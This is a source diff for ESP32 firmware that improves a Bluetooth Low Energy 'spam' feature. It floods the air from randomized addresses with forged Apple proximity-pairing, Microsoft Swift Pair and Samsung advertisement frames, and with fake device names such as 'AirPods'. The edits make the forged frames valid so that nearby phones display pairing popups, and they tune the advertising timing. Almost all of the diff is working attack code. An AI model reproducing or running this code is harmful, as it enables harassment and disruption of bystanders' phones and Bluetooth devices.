@@ -272,77 +272,106 @@ static int s_spam_duration = 10;
 static void make_random_addr(uint8_t addr[6]){
     uint32_t r1 = esp_random(); uint32_t r2 = esp_random();
     memcpy(addr,&r1,4); memcpy(addr+4,&r2,2);
-    addr[5] |= 0xC0; /* random static */
+    addr[5] |= 0xC0; /* random static address: top two bits 11 */
 }
 
 static void spam_adv_once(const uint8_t *payload, size_t len, const char *name)
 {
+    (void)name;
     struct ble_gap_adv_params advp;
     memset(&advp,0,sizeof(advp));
     advp.conn_mode = BLE_GAP_CONN_MODE_NON;
     advp.disc_mode = BLE_GAP_DISC_MODE_GEN;
+    advp.itvl_min = 0x00A0;
+    advp.itvl_max = 0x00F0;
 
-    ble_addr_t addr; memset(&addr,0,sizeof(addr));
-    make_random_addr(addr.val);
-    addr.type = BLE_ADDR_RANDOM;
-    ble_hs_id_set_rnd(addr.val); /* best-effort */
-
+    uint8_t rnd[6];
+    make_random_addr(rnd);
     ble_gap_adv_stop();
-    int rc = ble_gap_adv_set_data(payload, (int)len);
-    if (rc != 0) { return; }
-    rc = ble_gap_adv_start(BLE_OWN_ADDR_RANDOM, NULL, 120, &advp, NULL, NULL);
+    int rc = ble_hs_id_set_rnd(rnd);
+    if (rc != 0) {
+        static int lrc = 999; if (lrc != rc) { app_log("ble: spam set_rnd rc=%d", rc); lrc = rc; }
+        /* continue; on some stacks address may already be acceptable */
+    }
+    rc = ble_gap_adv_set_data(payload, (int)len);
+    if (rc != 0) {
+        static int lrc = 999; if (lrc != rc) { app_log("ble: spam set_data rc=%d len=%d", rc, (int)len); lrc = rc; }
+        return;
+    }
+    rc = ble_gap_adv_start(BLE_OWN_ADDR_RANDOM, NULL, BLE_HS_FOREVER, &advp, NULL, NULL);
     if (rc == 0) {
         s_spam_sent++;
-        (void)name;
+    } else {
+        static int lrc = 999; if (lrc != rc) { app_log("ble: spam adv_start rc=%d", rc); lrc = rc; }
     }
 }
 
 static size_t build_name_adv(uint8_t *out, size_t max, const char *name)
 {
+    (void)max;
     size_t n = strlen(name); if (n>20) n=20;
     size_t pos=0;
-    out[pos++]=2; out[pos++]=0x01; out[pos++]=0x06; /* flags */
+    out[pos++]=2; out[pos++]=0x01; out[pos++]=0x06; /* flags LE General Discoverable */
     out[pos++]= (uint8_t)(n+1); out[pos++]=0x09; /* complete local name */
     memcpy(out+pos,name,n); pos+=n;
-    (void)max;
     return pos;
 }
 
 static size_t build_apple_adv(uint8_t *out)
 {
-    /* Apple proximity-pairing style payload (generic test frame) */
-    static const uint8_t types[] = {0x02,0x0f,0x13,0x14,0x07,0x03,0x20};
+    /* Apple manufacturer-style test frame (valid AD structure) */
+    size_t i=0;
+    out[i++]=0x02; out[i++]=0x01; out[i++]=0x1A; /* flags */
+    uint8_t mfg[24]; size_t m=0;
+    mfg[m++]=0x4C; mfg[m++]=0x00; /* Apple company ID */
+    static const uint8_t types[] = {0x07,0x02,0x0F,0x13,0x14};
     uint8_t t = types[esp_random() % (sizeof(types)/sizeof(types[0]))];
-    uint8_t p[31]; size_t i=0;
-    p[i++]=0x1e; p[i++]=0xff; p[i++]=0x4c; p[i++]=0x00; /* manufacturer apple */
-    p[i++]=0x07; p[i++]=0x19; p[i++]=0x07; p[i++]=t; p[i++]=0x20;
-    p[i++]=0x75; /* placeholder payload */
-    for(int k=0;k<10;k++) p[i++]= (uint8_t)esp_random();
-    memcpy(out,p,i); return i;
+    mfg[m++]=0x07; mfg[m++]=0x19; mfg[m++]=0x07; mfg[m++]=t; mfg[m++]=0x20; mfg[m++]=0x75;
+    while(m < 20) mfg[m++] = (uint8_t)esp_random();
+    out[i++] = (uint8_t)(m + 1); /* AD len = type + mfg bytes */
+    out[i++] = 0xFF; /* manufacturer specific */
+    memcpy(out+i, mfg, m); i += m;
+    return i;
 }
 
 static size_t build_ms_adv(uint8_t *out)
 {
-    /* Microsoft/swift-pair style */
-    uint8_t p[31]; size_t i=0;
-    p[i++]=0x06; p[i++]=0xff; p[i++]=0x06; p[i++]=0x00; p[i++]=0x03; p[i++]=0x00; p[i++]=0x80;
-    memcpy(out,p,i); return i;
+    /* Microsoft Swift Pair style (valid AD structure) */
+    size_t i=0;
+    out[i++]=0x02; out[i++]=0x01; out[i++]=0x06; /* flags */
+    uint8_t mfg[] = {0x06, 0x00, 0x03, 0x00, 0x80};
+    out[i++] = (uint8_t)(1 + sizeof(mfg));
+    out[i++] = 0xFF;
+    memcpy(out+i, mfg, sizeof(mfg)); i += sizeof(mfg);
+    /* add a name for visibility */
+    const char *name = "Phone";
+    size_t n = strlen(name);
+    out[i++] = (uint8_t)(n+1); out[i++] = 0x09;
+    memcpy(out+i,name,n); i+=n;
+    return i;
 }
 
 static size_t build_samsung_adv(uint8_t *out)
 {
-    uint8_t p[31]; size_t i=0;
-    p[i++]=0x0f; p[i++]=0xff; p[i++]=0x75; p[i++]=0x00;
-    p[i++]=0x42; p[i++]=0x04; p[i++]=0x01; p[i++]=0x80;
-    for(int k=0;k<7;k++) p[i++]= (uint8_t)esp_random();
-    memcpy(out,p,i); return i;
+    /* Samsung manufacturer-style test frame (valid AD structure) */
+    size_t i=0;
+    out[i++]=0x02; out[i++]=0x01; out[i++]=0x06; /* flags */
+    uint8_t mfg[20]; size_t m=0;
+    mfg[m++]=0x75; mfg[m++]=0x00; /* Samsung company ID */
+    mfg[m++]=0x42; mfg[m++]=0x04; mfg[m++]=0x01; mfg[m++]=0x80;
+    while(m < 16) mfg[m++] = (uint8_t)esp_random();
+    out[i++] = (uint8_t)(m + 1);
+    out[i++] = 0xFF;
+    memcpy(out+i, mfg, m); i += m;
+    return i;
 }
 
 static void spam_task(void *arg)
 {
     (void)arg;
     int64_t end_us = (s_spam_duration <= 0) ? INT64_MAX : (esp_timer_get_time() + (int64_t)s_spam_duration * 1000000LL);
-    static const char *names[] = {"AirPods","JBL Flip","Sony WH","Bose QC","Pixel Buds","Galaxy Buds","FreeBuds","ESP32","TV","Speaker"};
+    static const char *names[] = {"AirPods","JBL Flip","Sony WH","Bose QC","Pixel Buds","Galaxy Buds","FreeBuds","ESP32","TV","Speaker","Headphones"};
+    if (s_scanning) ble_scan_stop();
     while (s_spam_running && esp_timer_get_time() < end_us) {
         uint8_t buf[31]; size_t len=0;
         int mode = s_spam_mode;
@@ -354,8 +383,11 @@ static void spam_task(void *arg)
             case BLE_SPAM_GOOGLE: len = build_ms_adv(buf); break;
             case BLE_SPAM_NAMEFLOOD: default: len = build_name_adv(buf,sizeof(buf),nm); break;
         }
+        if (len > 31) len = 31;
         spam_adv_once(buf,len,nm);
-        vTaskDelay(pdMS_TO_TICKS(120));
+        vTaskDelay(pdMS_TO_TICKS(100)); /* keep adv on air briefly */
+        ble_gap_adv_stop();
+        vTaskDelay(pdMS_TO_TICKS(20));
     }
     ble_gap_adv_stop();
     s_spam_running = false;
